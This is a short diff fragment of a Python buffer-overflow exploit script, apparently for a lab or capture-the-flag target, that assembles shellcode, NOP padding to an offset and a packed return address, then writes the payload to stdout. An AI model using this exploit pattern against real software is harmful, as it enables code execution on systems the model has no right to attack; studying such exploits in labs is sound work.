@@ -21,4 +21,4 @@ payload = shellcode
 payload += b"\x90" * (OFFSET - len(shellcode))
 payload += struct.pack("<Q", BUF)
 
-os.write(1, payload)
+sys.stdout.buffer.write(payload)
